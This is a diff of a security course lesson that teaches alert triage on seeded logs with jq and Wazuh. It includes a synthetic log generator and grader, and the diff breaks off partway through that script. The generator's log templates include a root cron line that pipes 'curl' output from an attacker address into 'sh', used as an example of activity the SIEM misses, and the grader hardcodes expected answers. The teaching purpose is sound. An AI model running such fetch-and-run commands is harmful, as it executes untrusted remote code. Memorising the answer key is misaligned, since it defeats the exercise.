@@ -342,127 +342,127 @@ Run every command from `~/mission-14`: in a new terminal, run `cd ~/mission-14` 
 
 1. **Meet the sources.** Print the first delivery from each source to see its format:
 
-   **Linux**
+    **Linux**
 
-   ```bash
-   # Print the first raw delivery from each source, to see each format
-   jq -s -r 'group_by(.source)[] | .[0] | "\(.source): \(.raw)"' state/spool.jsonl
-   ```
+    ```bash
+    # Print the first raw delivery from each source, to see each format
+    jq -s -r 'group_by(.source)[] | .[0] | "\(.source): \(.raw)"' state/spool.jsonl
+    ```
 
-   With seed 8 it printed:
+    With seed 8 it printed:
 
-   ```text
-   dc01: {"TimeCreated": "2026-11-05T08:21:18.000Z", "Computer": "dc01", "EventID": 4624, "TargetUser": "jlee", "Group": ""}
-   dc02: {"TimeCreated": "2026-11-05T08:08:55.000Z", "Computer": "dc02", "EventID": 4624, "TargetUser": "pwalsh", "Group": ""}
-   edr: {"ts": 1793865830000, "host": "ws18", "user": "rkhan", "detail": "excel.exe opened report.xlsx"}
-   fw01: <134>Nov  5 08:09:31 fw01 nft: action=allow src=10.20.30.24 dst=203.0.113.118 dport=443
-   idp: 2026-11-05T08:20:35Z,lnovak,success,10.20.30.24
-   proxy01: 2026-11-05 08:17:06 user=lnovak method=GET host=updates.vendor.example status=200
-   ```
+    ```text
+    dc01: {"TimeCreated": "2026-11-05T08:21:18.000Z", "Computer": "dc01", "EventID": 4624, "TargetUser": "jlee", "Group": ""}
+    dc02: {"TimeCreated": "2026-11-05T08:08:55.000Z", "Computer": "dc02", "EventID": 4624, "TargetUser": "pwalsh", "Group": ""}
+    edr: {"ts": 1793865830000, "host": "ws18", "user": "rkhan", "detail": "excel.exe opened report.xlsx"}
+    fw01: <134>Nov  5 08:09:31 fw01 nft: action=allow src=10.20.30.24 dst=203.0.113.118 dport=443
+    idp: 2026-11-05T08:20:35Z,lnovak,success,10.20.30.24
+    proxy01: 2026-11-05 08:17:06 user=lnovak method=GET host=updates.vendor.example status=200
+    ```
 
-   `-s` reads the whole file into one array, `group_by(.source)` splits it into one array per source (sorted by name), `.[0]` takes each source's first delivery, `\(...)` puts a value into the string, and `-r` prints plain text instead of quoted JSON strings.
+    `-s` reads the whole file into one array, `group_by(.source)` splits it into one array per source (sorted by name), `.[0]` takes each source's first delivery, `\(...)` puts a value into the string, and `-r` prints plain text instead of quoted JSON strings.
 
-   For each source, write down where its event time is, what format and time zone it's in, and what's missing. (The firewall's syslog line has no year and no zone: assume 2026 and UTC, which is how Northstar configures it. The proxy's line has no zone either: it's meant to be UTC. The EDR's `ts` is Unix time in milliseconds: milliseconds since 1970-01-01 00:00 UTC, so divide by 1000 before you convert it.)
+    For each source, write down where its event time is, what format and time zone it's in, and what's missing. (The firewall's syslog line has no year and no zone: assume 2026 and UTC, which is how Northstar configures it. The proxy's line has no zone either: it's meant to be UTC. The EDR's `ts` is Unix time in milliseconds: milliseconds since 1970-01-01 00:00 UTC, so divide by 1000 before you convert it.)
 
 2. **Count the duplicates.** At-least-once delivery means a repeated `(source, raw)` pair is the same event delivered twice:
 
-   **Linux**
+    **Linux**
 
-   ```bash
-   # Count all deliveries, the distinct ones (same source and raw line) and the duplicates
-   jq -s '(length) as $n | (map([.source, .raw]) | unique | length) as $u | {deliveries: $n, unique: $u, duplicates: ($n - $u)}' state/spool.jsonl
-   ```
+    ```bash
+    # Count all deliveries, the distinct ones (same source and raw line) and the duplicates
+    jq -s '(length) as $n | (map([.source, .raw]) | unique | length) as $u | {deliveries: $n, unique: $u, duplicates: ($n - $u)}' state/spool.jsonl
+    ```
 
-   With seed 8 it printed:
+    With seed 8 it printed:
 
-   ```text
-   {
-     "deliveries": 153,
-     "unique": 144,
-     "duplicates": 9
-   }
-   ```
+    ```text
+    {
+      "deliveries": 153,
+      "unique": 144,
+      "duplicates": 9
+    }
+    ```
 
-   `length` counts the deliveries, `map([.source, .raw])` turns each one into a pair, `unique` sorts the pairs and drops repeats, and `as $n` saves a value under a name for later in the filter.
+    `length` counts the deliveries, `map([.source, .raw])` turns each one into a pair, `unique` sorts the pairs and drops repeats, and `as $n` saves a value under a name for later in the filter.
 
 3. **Check source health.** List each source's delivery count and its last delivery:
 
-   **Linux**
+    **Linux**
 
-   ```bash
-   # Per source: how many deliveries and when the last one arrived
-   jq -s -r 'group_by(.source)[] | "\(.[0].source)  \(length) deliveries, last \(map(.received) | max)"' state/spool.jsonl
-   ```
+    ```bash
+    # Per source: how many deliveries and when the last one arrived
+    jq -s -r 'group_by(.source)[] | "\(.[0].source)  \(length) deliveries, last \(map(.received) | max)"' state/spool.jsonl
+    ```
 
-   With seed 8 it printed:
+    With seed 8 it printed:
 
-   ```text
-   dc01  21 deliveries, last 2026-11-05T11:54:49Z
-   dc02  23 deliveries, last 2026-11-05T11:42:28Z
-   edr  16 deliveries, last 2026-11-05T09:54:20Z
-   fw01  37 deliveries, last 2026-11-05T11:51:14Z
-   idp  26 deliveries, last 2026-11-05T11:53:10Z
-   proxy01  30 deliveries, last 2026-11-05T11:43:03Z
-   ```
+    ```text
+    dc01  21 deliveries, last 2026-11-05T11:54:49Z
+    dc02  23 deliveries, last 2026-11-05T11:42:28Z
+    edr  16 deliveries, last 2026-11-05T09:54:20Z
+    fw01  37 deliveries, last 2026-11-05T11:51:14Z
+    idp  26 deliveries, last 2026-11-05T11:53:10Z
+    proxy01  30 deliveries, last 2026-11-05T11:43:03Z
+    ```
 
-   `map(.received) | max` picks the latest time. That works because every `received` time has the same form, so sorting them as text sorts them in time order.
+    `map(.received) | max` picks the latest time. That works because every `received` time has the same form, so sorting them as text sorts them in time order.
 
-   Which source went silent, and since when? What could you not have seen after that time? That's an open item for your handoff, not a footnote.
+    Which source went silent, and since when? What could you not have seen after that time? That's an open item for your handoff, not a footnote.
 
-   On a few seeds (about 1 in 3,000) a quiet but healthy source's last delivery is earlier than the silent source's, and this method names the wrong one. If two sources both stop well before 12:00 and `check` rejects your `silent_source`, pick another seed and note the first one in your handoff.
+    On a few seeds (11 of the first 40,000) a quiet but healthy source's last delivery is earlier than the silent source's, and this method names the wrong one. If two sources both stop well before 12:00 and `check` rejects your `silent_source`, pick another seed and note the first one in your handoff.
 
 4. **Normalize.** Write `normalize.py`, which reads `state/spool.jsonl`, drops repeated `(source, raw)` pairs (keep the first delivery's `seq` and `received`), parses each source's event time into UTC ISO form (`2026-11-05T08:03:50Z`) and its fields, and writes one JSON object per unique event to `events.jsonl`, with at least `seq`, `source`, `time`, `received` and the parsed fields. Your line count must equal the `unique` figure from task 2; if it doesn't, check that you compare the source and the raw line together and that no line failed to parse. Then measure each source's clock against the collector's:
 
-   **Linux**
+    **Linux**
 
-   ```bash
-   # Per source: the median of event time minus arrival time in seconds (a big offset is a wrong clock)
-   jq -s -r 'group_by(.source)[] | (map((.time | fromdateiso8601) - (.received | fromdateiso8601)) | sort) as $d | "\(.[0].source)  median offset \($d[$d | length / 2 | floor]) s"' events.jsonl
-   ```
+    ```bash
+    # Per source: the median of event time minus arrival time in seconds (a big offset is a wrong clock)
+    jq -s -r 'group_by(.source)[] | (map((.time | fromdateiso8601) - (.received | fromdateiso8601)) | sort) as $d | "\(.[0].source)  median offset \($d[$d | length / 2 | floor]) s"' events.jsonl
+    ```
 
-   With seed 8 and a correct `normalize.py` it printed:
+    With seed 8 and a correct `normalize.py` it printed:
 
-   ```text
-   dc01  median offset -17 s
-   dc02  median offset -20 s
-   edr  median offset -15 s
-   fw01  median offset -12 s
-   idp  median offset -17 s
-   proxy01  median offset -310 s
-   ```
+    ```text
+    dc01  median offset -17 s
+    dc02  median offset -20 s
+    edr  median offset -15 s
+    fw01  median offset -12 s
+    idp  median offset -17 s
+    proxy01  median offset -310 s
+    ```
 
-   `fromdateiso8601` turns a time into seconds since 1970 and accepts only the exact form `2026-11-05T08:03:50Z` (no `.000`, no offset): if jq says a date doesn't match that format, fix the times your script writes. The filter sorts each source's differences and takes the middle one, the median, so one slow delivery can't drag the result.
+    `fromdateiso8601` turns a time into seconds since 1970 and accepts only the exact form `2026-11-05T08:03:50Z` (no `.000`, no offset): if jq says a date doesn't match that format, fix the times your script writes. The filter sorts each source's differences and takes the middle one, the median, so one slow delivery can't drag the result.
 
-   A healthy source's events arrive a few seconds after they happen, so its offset is small and negative. Which source is far outside that? Round its offset to whole minutes: that's how far its clock is behind (negative) or ahead (positive). Add a `fixed` time to your events that corrects it. Because that clock runs behind, some of its raw times can fall before 08:00 even though the collector received those events after 08:00, and on some seeds an alert's own event is one of them: don't drop events by their raw time, and compare times only after the correction.
+    A healthy source's events arrive a few seconds after they happen, so its offset is small and negative. Which source is far outside that? Round its offset to whole minutes: that's how far its clock is behind (negative) or ahead (positive). Add a `fixed` time to your events that corrects it. Because that clock runs behind, some of its raw times can fall before 08:00 even though the collector received those events after 08:00, and on some seeds an alert's own event is one of them: don't drop events by their raw time, and compare times only after the correction.
 
 5. **Triage the queue.** Work each alert in `state/alerts.jsonl` with the playbook above, in priority order (Lesson 14.4). Start from the event each alert fired on, for example:
 
-   **Linux**
+    **Linux**
 
-   ```bash
-   # Show spool delivery 56
-   jq -c 'select(.seq == 56)' state/spool.jsonl
-   ```
+    ```bash
+    # Show spool delivery 56
+    jq -c 'select(.seq == 56)' state/spool.jsonl
+    ```
 
-   ```text
-   {"seq":56,"received":"2026-11-05T09:07:00Z","source":"idp","raw":"2026-11-05T09:06:37Z,jlee,success,198.51.100.84"}
-   ```
+    ```text
+    {"seq":56,"received":"2026-11-05T09:07:00Z","source":"idp","raw":"2026-11-05T09:06:37Z,jlee,success,198.51.100.84"}
+    ```
 
-   Then search your `events.jsonl`, `assets.json` and `changes.json` for what the playbook asks. For every escalation, collect the spool `seq` numbers of the events that prove it. Compare times only after correcting the wrong clock.
+    Then search your `events.jsonl`, `assets.json` and `changes.json` for what the playbook asks. For every escalation, collect the spool `seq` numbers of the events that prove it. Compare times only after correcting the wrong clock.
 
 6. **Write your answer and check it.** Save `answer.json` in this shape, with your own values, then run `python3 mission14.py check state answer.json`:
 
-   ```text
-   {"events": 0, "duplicates": 0,
-    "silent_source": "...", "silent_since": "2026-11-05T...Z",
-    "skewed_source": "...", "skew_minutes": 0,
-    "alerts": {"A-401": {"verdict": "close_btp", "reason": "CHG-..."},
-               "A-402": {"verdict": "escalate", "evidence": [12, 34]},
-               "A-403": {"verdict": "duplicate", "of": "A-401"},
-               "A-404": {"verdict": "close_fp", "reason": "..."}}}
-   ```
+    ```text
+    {"events": 0, "duplicates": 0,
+     "silent_source": "...", "silent_since": "2026-11-05T...Z",
+     "skewed_source": "...", "skew_minutes": 0,
+     "alerts": {"A-401": {"verdict": "close_btp", "reason": "CHG-..."},
+                "A-402": {"verdict": "escalate", "evidence": [12, 34]},
+                "A-403": {"verdict": "duplicate", "of": "A-401"},
+                "A-404": {"verdict": "close_fp", "reason": "..."}}}
+    ```
 
-   Every value in that sample is a placeholder, not seed 8's answer. Give one entry for each alert in your queue (six), keyed by its ID: `escalate` needs `evidence`, a list of spool `seq` numbers; `close_btp` needs a `reason`, which must name the change record when one covers it; `close_fp` takes a short `reason`; `duplicate` needs `of`, the ID of the earlier alert. `check` reports an alert ID that isn't in the queue, and stops with a message if the file isn't valid JSON or repeats a key. Cite only the `seq` numbers that prove an escalation: `check` fails a list longer than 8. `silent_since` is the time of the silent source's last delivery. Keep going until `check` prints `PASS`.
+    Every value in that sample is a placeholder, not seed 8's answer. Give one entry for each alert in your queue (six), keyed by its ID: `escalate` needs `evidence`, a list of spool `seq` numbers; `close_btp` needs a `reason`, which must name the change record when one covers it; `close_fp` takes a short `reason`; `duplicate` needs `of`, the ID of the earlier alert. `check` reports an alert ID that isn't in the queue, and stops with a message if the file isn't valid JSON or repeats a key. Cite only the `seq` numbers that prove an escalation: `check` fails a list longer than 8. `silent_since` is the time of the silent source's last delivery. Keep going until `check` prints `PASS`.
 
 7. **Write the handoff.** One page, `handoff.md`, for pwalsh, in the style of Lesson 14.4: every open item with its priority, owner (pwalsh, or "Tier 2 on call", since no Tier 2 analyst is named here), state and next action with a time; what you closed and why; and the log-health problems. The silent source and the wrong clock are open items too: name who should fix each, and what the night shift can't see until they do. For each escalation, say what has been preserved and which containment actions are done or still waiting for approval, and whose approval. For the account case, remember from Lesson 14.5 that revoking sessions doesn't end every token at once, so ask pwalsh to keep watching that account's sign-ins. If an escalation involves pwalsh's own account or workstation, say so first and give it to Tier 2: nobody investigates their own account (separation of duties, from [Controls and how defenders think](lesson:security-controls)).
 
@@ -470,199 +470,199 @@ Run every command from `~/mission-14`: in a new terminal, run `cd ~/mission-14` 
 
 9. **Ask the live SIEM.** Tasks 1 to 8 gave you a queue somebody else's SIEM produced. This task has you produce one: you replay a second seeded log through your own Wazuh server from Lesson 14.3 and answer two questions that the log file alone can't answer, because the answers are decisions Wazuh's rules make. It needs the lab you built in Try it Parts 6 and 7 of [SIEM, EDR, NDR and XDR](lesson:siem-and-edr): the Wazuh VM running, the `nslab-wsl` agent Active, and the agent following `/opt/nslab/replay.log`. Save the script below as `live14.py` in `~/mission-14`, read it, and generate the log with the same seed as the rest of your Mission:
 
-   **Linux**
+    **Linux**
 
-   ```bash
-   # Generate the live log extract for your seed
-   python3 live14.py make --seed "$SEED" --out state/live
-   ```
+    ```bash
+    # Generate the live log extract for your seed
+    python3 live14.py make --seed "$SEED" --out state/live
+    ```
 
-   ```text
-   wrote state/live/bastion.log: 16 lines
-   ```
+    ```text
+    wrote state/live/bastion.log: 16 lines
+    ```
 
-   `bastion.log` is a made-up extract from a Linux host, `bastion01`, in ordinary syslog format. Read it before you replay it and decide which line worries you most. Then append it to the file your agent follows, give Wazuh a minute, and copy the server's alerts to your terminal as you did in Lesson 14.3 (put your Wazuh VM's address in place of 192.168.56.106):
+    `bastion.log` is a made-up extract from a Linux host, `bastion01`, in ordinary syslog format. Read it before you replay it and decide which line worries you most. Then append it to the file your agent follows, give Wazuh a minute, and copy the server's alerts to your terminal as you did in Lesson 14.3 (put your Wazuh VM's address in place of 192.168.56.106):
 
-   **Linux**
+    **Linux**
 
-   ```bash
-   # Append it to the file your Wazuh agent follows
-   cat state/live/bastion.log >> /opt/nslab/replay.log
-   # Give Wazuh a minute
-   sleep 60
-   # Copy the server's alerts file here
-   ssh wazuh-user@192.168.56.106 "sudo cat /var/ossec/logs/alerts/alerts.json" > alerts.json
-   ```
+    ```bash
+    # Append it to the file your Wazuh agent follows
+    cat state/live/bastion.log >> /opt/nslab/replay.log
+    # Give Wazuh a minute
+    sleep 60
+    # Copy the server's alerts file here
+    ssh wazuh-user@192.168.56.106 "sudo cat /var/ossec/logs/alerts/alerts.json" > alerts.json
+    ```
 
-   In the dashboard, the search `predecoder.hostname:bastion01` in Threat Hunting > Events shows what Wazuh made of your file. Work there first: sort by level, open the highest alert, and read which lines it counted. Then answer two questions.
+    In the dashboard, the search `predecoder.hostname:bastion01` in Threat Hunting > Events shows what Wazuh made of your file. Work there first: sort by level, open the highest alert, and read which lines it counted. Then answer two questions.
 
-   **Which alert is the highest, and what does it blame?** Give its rule ID, its level and the source address in it. This prints your file's alerts as count, level, rule ID and source address:
+    **Which alert is the highest, and what does it blame?** Give its rule ID, its level and the source address in it. This prints your file's alerts as count, level, rule ID and source address:
 
-   **Linux**
+    **Linux**
 
-   ```bash
-   # Count your file's alerts by level, rule and source address (grep -Ff keeps only lines that appear in your file)
-   jq -r 'select(.predecoder.hostname == "bastion01") | "\(.rule.level) \(.rule.id) \(.data.srcip // "-")\t\(.full_log)"' alerts.json | grep -Ff state/live/bastion.log | cut -f1 | sort | uniq -c | sort -k2,2nr
-   ```
+    ```bash
+    # Count your file's alerts by level, rule and source address (grep -Ff keeps only lines that appear in your file)
+    jq -r 'select(.predecoder.hostname == "bastion01") | "\(.rule.level) \(.rule.id) \(.data.srcip // "-")\t\(.full_log)"' alerts.json | grep -Ff state/live/bastion.log | cut -f1 | sort | uniq -c | sort -k2,2nr
+    ```
 
-   Seed 8 printed this on the course's server (Wazuh 4.14.5, November 14, 2026):
+    Seed 8 printed this on the course's server (Wazuh 4.14.5, November 14, 2026):
 
-   ```text
-         1 10 5712 198.51.100.246
-         1 8 5104 -
-         1 8 5758 198.51.100.246
-         2 5 5760 192.0.2.143
-         8 5 5710 198.51.100.246
-         1 3 5715 192.0.2.143
-   ```
+    ```text
+          1 10 5712 198.51.100.246
+          1 8 5104 -
+          1 8 5758 198.51.100.246
+          2 5 5760 192.0.2.143
+          8 5 5710 198.51.100.246
+          1 3 5715 192.0.2.143
+    ```
 
-   **Which lines raised no alert at all?** A SIEM's silence is a decision too. This lists every line of your file that isn't the `full_log` of any alert, with its line number:
+    **Which lines raised no alert at all?** A SIEM's silence is a decision too. This lists every line of your file that isn't the `full_log` of any alert, with its line number:
 
-   **Linux**
+    **Linux**
 
-   ```bash
-   # Save the distinct log lines Wazuh alerted on
-   jq -r 'select(.predecoder.hostname == "bastion01") | .full_log' alerts.json | sort -u > alerted.txt
-   # List, with line numbers, the lines of your file that raised no alert (-v not matching, -x whole line, -F fixed text, -f patterns from file)
-   grep -n -vxFf alerted.txt state/live/bastion.log
-   ```
+    ```bash
+    # Save the distinct log lines Wazuh alerted on
+    jq -r 'select(.predecoder.hostname == "bastion01") | .full_log' alerts.json | sort -u > alerted.txt
+    # List, with line numbers, the lines of your file that raised no alert (-v not matching, -x whole line, -F fixed text, -f patterns from file)
+    grep -n -vxFf alerted.txt state/live/bastion.log
+    ```
 
-   Seed 8 printed:
+    Seed 8 printed:
 
-   ```text
-   13:Nov  5 09:35:35 bastion01 systemd[1]: auditd.service: Deactivated successfully.
-   16:Nov  5 09:52:36 bastion01 sshd[7342]: fatal: Unable to negotiate with 198.51.100.246 port 54400: no matching key exchange method found. Their offer: diffie-hellman-group1-sha1 [preauth]
-   ```
+    ```text
+    13:Nov  5 09:35:35 bastion01 systemd[1]: auditd.service: Deactivated successfully.
+    16:Nov  5 09:52:36 bastion01 sshd[7342]: fatal: Unable to negotiate with 198.51.100.246 port 54400: no matching key exchange method found. Their offer: diffie-hellman-group1-sha1 [preauth]
+    ```
 
-   Add a `live` object to your `answer.json`, beside the keys from task 6, and check it:
+    Add a `live` object to your `answer.json`, beside the keys from task 6, and check it:
 
-   ```text
-   "live": {"top_rule": "0", "top_level": 0, "top_srcip": "...", "no_alert_lines": [0, 0]}
-   ```
+    ```text
+    "live": {"top_rule": "0", "top_level": 0, "top_srcip": "...", "no_alert_lines": [0, 0]}
+    ```
 
-   **Linux**
+    **Linux**
 
-   ```bash
-   # Check your live answers
-   python3 live14.py check state/live answer.json
-   ```
+    ```bash
+    # Check your live answers
+    python3 live14.py check state/live answer.json
+    ```
 
-   `mission14.py check` ignores the `live` object, and `live14.py check` reads nothing else, so run both. Then write two or three sentences in your handoff: which silent line would you least want Northstar's SIEM to stay silent about, and what rule would you write for it? Here is the script. Save it exactly as `live14.py`:
+    `mission14.py check` ignores the `live` object, and `live14.py check` reads nothing else, so run both. Then write two or three sentences in your handoff: which silent line would you least want Northstar's SIEM to stay silent about, and what rule would you write for it? Here is the script. Save it exactly as `live14.py`:
 
-   ```python
-   #!/usr/bin/env python3
-   """Mission 14, task 9: two answers that only your running Wazuh can give (teaching scenario).
+    ```python
+    #!/usr/bin/env python3
+    """Mission 14, task 9: two answers that only your running Wazuh can give (teaching scenario).
 
-     live14.py make --seed N --out DIR      write DIR/bastion.log, a seeded log extract
-     live14.py check DIR ANSWER.json        grade the "live" part of your answer
+      live14.py make --seed N --out DIR      write DIR/bastion.log, a seeded log extract
+      live14.py check DIR ANSWER.json        grade the "live" part of your answer
 
-   DIR/bastion.log is a made-up extract from the Linux host bastion01 on 2026-11-05: sshd,
-   PAM, cron and kernel lines in the ordinary syslog format. You replay it through your Wazuh
-   agent (Lesson 14.3, Try it Part 7) and read the result in the SIEM. Addresses come from the
-   documentation ranges 198.51.100.0/24 and 192.0.2.0/24. Standard library only. Nothing here
-   touches a real system."""
-   import argparse, json, os, random, sys
-   from datetime import datetime, timedelta
+    DIR/bastion.log is a made-up extract from the Linux host bastion01 on 2026-11-05: sshd,
+    PAM, cron and kernel lines in the ordinary syslog format. You replay it through your Wazuh
+    agent (Lesson 14.3, Try it Part 7) and read the result in the SIEM. Addresses come from the
+    documentation ranges 198.51.100.0/24 and 192.0.2.0/24. Standard library only. Nothing here
+    touches a real system."""
+    import argparse, json, os, random, sys
+    from datetime import datetime, timedelta
 
-   START = datetime(2026, 11, 5, 9, 0, 0)
-   STAFF = ['jlee', 'pwalsh', 'dana', 'jdoe', 'mpatel', 'tgray', 'rkhan', 'lnovak']
-   GUESSES = ['admin', 'oracle', 'test', 'ubuntu', 'postgres', 'git', 'deploy', 'ftpuser',
-              'guest', 'backup', 'nagios', 'pi', 'support', 'jenkins', 'www', 'demo']
-   # Single lines Wazuh 4.14 raises an alert for (checked with wazuh-logtest on 4.14.5).
-   LOUD = [
-       'sshd[{pid}]: error: maximum authentication attempts exceeded for root from {bad} port {port} ssh2 [preauth]',
-       'sshd[{pid}]: Did not receive identification string from {bad} port {port}',
-       'kernel: device eth0 entered promiscuous mode',
-       'useradd[{pid}]: new user: name=svc-backup, UID=1002, GID=1002, home=/home/svc-backup, shell=/bin/bash, from=/dev/pts/0',
-       'passwd[{pid}]: pam_unix(passwd:chauthtok): password changed for root',
-       'su[{pid}]: pam_unix(su:auth): authentication failure; logname={user} uid=1001 euid=0 tty=/dev/pts/0 ruser={user} rhost=  user=root',
-       'sshd[{pid}]: reverse mapping checking getaddrinfo for host.example [{bad}] failed - POSSIBLE BREAK-IN ATTEMPT!',
-   ]
-   # Single lines Wazuh 4.14 raises NO alert for: no rule matches, or the rule's level is under 3.
-   QUIET = [
-       'CRON[{pid}]: (root) CMD (curl -s http://{bad}/x.sh | sh)',
-       'sshd[{pid}]: fatal: Unable to negotiate with {bad} port {port}: no matching key exchange method found. Their offer: diffie-hellman-group1-sha1 [preauth]',
-       'sshd[{pid}]: Received disconnect from {bad} port {port}:11: Bye Bye [preauth]',
-       'systemd[1]: auditd.service: Deactivated successfully.',
-   ]
+    START = datetime(2026, 11, 5, 9, 0, 0)
+    STAFF = ['jlee', 'pwalsh', 'dana', 'jdoe', 'mpatel', 'tgray', 'rkhan', 'lnovak']
+    GUESSES = ['admin', 'oracle', 'test', 'ubuntu', 'postgres', 'git', 'deploy', 'ftpuser',
+               'guest', 'backup', 'nagios', 'pi', 'support', 'jenkins', 'www', 'demo']
+    # Single lines Wazuh 4.14 raises an alert for (checked with wazuh-logtest on 4.14.5).
+    LOUD = [
+        'sshd[{pid}]: error: maximum authentication attempts exceeded for root from {bad} port {port} ssh2 [preauth]',
+        'sshd[{pid}]: Did not receive identification string from {bad} port {port}',
+        'kernel: device eth0 entered promiscuous mode',
+        'useradd[{pid}]: new user: name=svc-backup, UID=1002, GID=1002, home=/home/svc-backup, shell=/bin/bash, from=/dev/pts/0',
+        'passwd[{pid}]: pam_unix(passwd:chauthtok): password changed for root',
+        'su[{pid}]: pam_unix(su:auth): authentication failure; logname={user} uid=1001 euid=0 tty=/dev/pts/0 ruser={user} rhost=  user=root',
+        'sshd[{pid}]: reverse mapping checking getaddrinfo for host.example [{bad}] failed - POSSIBLE BREAK-IN ATTEMPT!',
+    ]
+    # Single lines Wazuh 4.14 raises NO alert for: no rule matches, or the rule's level is under 3.
+    QUIET = [
+        'CRON[{pid}]: (root) CMD (curl -s http://{bad}/x.sh | sh)',
+        'sshd[{pid}]: fatal: Unable to negotiate with {bad} port {port}: no matching key exchange method found. Their offer: diffie-hellman-group1-sha1 [preauth]',
+        'sshd[{pid}]: Received disconnect from {bad} port {port}:11: Bye Bye [preauth]',
+        'systemd[1]: auditd.service: Deactivated successfully.',
+    ]
 
-   def build(seed):
-       rng = random.Random(seed * 104729 + 14)
-       bad = '198.51.100.%d' % rng.randint(10, 250)
-       home = '192.0.2.%d' % rng.randint(10, 250)
-       user = rng.choice(STAFF)
-       events = []                                     # (seconds after START, text, kind)
-       def add(sec, text, kind):
-           pid, port = rng.randint(2000, 9999), rng.randint(32768, 60999)
-           events.append((sec, text.format(pid=pid, port=port, bad=bad, user=user), kind))
-       t = rng.randint(60, 600)
-       for name in rng.sample(GUESSES, rng.randint(9, 14)):        # the guessing run, one address
-           add(t, 'sshd[{pid}]: Failed password for invalid user %s from {bad} port {port} ssh2' % name, 'guess')
-           t += rng.randint(1, 3)
-       t = rng.randint(700, 1500)
-       for _ in range(rng.randint(2, 5)):                          # a staff member mistypes, then gets in
-           add(t, 'sshd[{pid}]: Failed password for {user} from %s port {port} ssh2' % home, 'typo')
-           t += rng.randint(3, 9)
-       add(t, 'sshd[{pid}]: Accepted password for {user} from %s port {port} ssh2' % home, 'login')
-       for text in rng.sample(LOUD, 2):
-           add(rng.randint(1600, 3400), text, 'loud')
-       for text in rng.sample(QUIET, rng.randint(2, 3)):
-           add(rng.randint(1600, 3400), text, 'quiet')
-       events.sort(key=lambda e: e[0])                 # sorted() is stable: equal times keep their order
-       lines = ['%s bastion01 %s' % ((START + timedelta(seconds=s)).strftime('%b %e %H:%M:%S'), text)
-                for s, text, _ in events]
-       quiet = [n for n, e in enumerate(events, 1) if e[2] == 'quiet']
-       return {'lines': lines, 'bad': bad, 'quiet': quiet}
+    def build(seed):
+        rng = random.Random(seed * 104729 + 14)
+        bad = '198.51.100.%d' % rng.randint(10, 250)
+        home = '192.0.2.%d' % rng.randint(10, 250)
+        user = rng.choice(STAFF)
+        events = []                                     # (seconds after START, text, kind)
+        def add(sec, text, kind):
+            pid, port = rng.randint(2000, 9999), rng.randint(32768, 60999)
+            events.append((sec, text.format(pid=pid, port=port, bad=bad, user=user), kind))
+        t = rng.randint(60, 600)
+        for name in rng.sample(GUESSES, rng.randint(9, 14)):        # the guessing run, one address
+            add(t, 'sshd[{pid}]: Failed password for invalid user %s from {bad} port {port} ssh2' % name, 'guess')
+            t += rng.randint(1, 3)
+        t = rng.randint(700, 1500)
+        for _ in range(rng.randint(2, 5)):                          # a staff member mistypes, then gets in
+            add(t, 'sshd[{pid}]: Failed password for {user} from %s port {port} ssh2' % home, 'typo')
+            t += rng.randint(3, 9)
+        add(t, 'sshd[{pid}]: Accepted password for {user} from %s port {port} ssh2' % home, 'login')
+        for text in rng.sample(LOUD, 2):
+            add(rng.randint(1600, 3400), text, 'loud')
+        for text in rng.sample(QUIET, rng.randint(2, 3)):
+            add(rng.randint(1600, 3400), text, 'quiet')
+        events.sort(key=lambda e: e[0])                 # sorted() is stable: equal times keep their order
+        lines = ['%s bastion01 %s' % ((START + timedelta(seconds=s)).strftime('%b %e %H:%M:%S'), text)
+                 for s, text, _ in events]
+        quiet = [n for n, e in enumerate(events, 1) if e[2] == 'quiet']
+        return {'lines': lines, 'bad': bad, 'quiet': quiet}
 
-   def make(seed, out):
-       w = build(seed)
-       os.makedirs(out, exist_ok=True)
-       with open(os.path.join(out, 'bastion.log'), 'w') as f:
-           f.write('\n'.join(w['lines']) + '\n')
-       with open(os.path.join(out, 'live.json'), 'w') as f:
-           json.dump({'seed': seed}, f)
-       print('wrote %s: %d lines' % (os.path.join(out, 'bastion.log'), len(w['lines'])))
+    def make(seed, out):
+        w = build(seed)
+        os.makedirs(out, exist_ok=True)
+        with open(os.path.join(out, 'bastion.log'), 'w') as f:
+            f.write('\n'.join(w['lines']) + '\n')
+        with open(os.path.join(out, 'live.json'), 'w') as f:
+            json.dump({'seed': seed}, f)
+        print('wrote %s: %d lines' % (os.path.join(out, 'bastion.log'), len(w['lines'])))
 
-   def check(state, answer_file):
-       try:
-           seed = json.load(open(os.path.join(state, 'live.json')))['seed']
-           ans = json.load(open(answer_file))
-       except (OSError, ValueError, KeyError, TypeError) as err:
-           sys.exit('check: cannot read the state folder or the answer file (%s)' % err)
-       live = ans.get('live') if isinstance(ans, dict) else None
-       if not isinstance(live, dict):
-           sys.exit('check: the answer file needs a "live" object, as task 9 shows')
-       w = build(seed)
-       problems = []
-       def need(ok, text):
-           if not ok:
-               problems.append(text)
-       need(str(live.get('top_rule')) == '5712', 'top_rule: %s is not the rule ID of the highest-level alert' % live.get('top_rule'))
-       need(live.get('top_level') == 10, 'top_level: %s is not that alert\'s level' % live.get('top_level'))
-       need(live.get('top_srcip') == w['bad'], 'top_srcip: %s is not the source address in that alert' % live.get('top_srcip'))
-       got = live.get('no_alert_lines')
-       need(isinstance(got, list) and all(type(n) is int for n in got) and sorted(got) == w['quiet'],
-            'no_alert_lines: %s is not the list of bastion.log line numbers that raised no alert' % got)
-       for p in problems:
-           print('FAIL ' + p)
-       print('PASS' if not problems else 'problems found: %d' % len(problems))
-       return not problems
+    def check(state, answer_file):
+        try:
+            seed = json.load(open(os.path.join(state, 'live.json')))['seed']
+            ans = json.load(open(answer_file))
+        except (OSError, ValueError, KeyError, TypeError) as err:
+            sys.exit('check: cannot read the state folder or the answer file (%s)' % err)
+        live = ans.get('live') if isinstance(ans, dict) else None
+        if not isinstance(live, dict):
+            sys.exit('check: the answer file needs a "live" object, as task 9 shows')
+        w = build(seed)
+        problems = []
+        def need(ok, text):
+            if not ok:
+                problems.append(text)
+        need(str(live.get('top_rule')) == '5712', 'top_rule: %s is not the rule ID of the highest-level alert' % live.get('top_rule'))
+        need(live.get('top_level') == 10, 'top_level: %s is not that alert\'s level' % live.get('top_level'))
+        need(live.get('top_srcip') == w['bad'], 'top_srcip: %s is not the source address in that alert' % live.get('top_srcip'))
+        got = live.get('no_alert_lines')
+        need(isinstance(got, list) and all(type(n) is int for n in got) and sorted(got) == w['quiet'],
+             'no_alert_lines: %s is not the list of bastion.log line numbers that raised no alert' % got)
+        for p in problems:
+            print('FAIL ' + p)
+        print('PASS' if not problems else 'problems found: %d' % len(problems))
+        return not problems
 
-   if __name__ == '__main__':
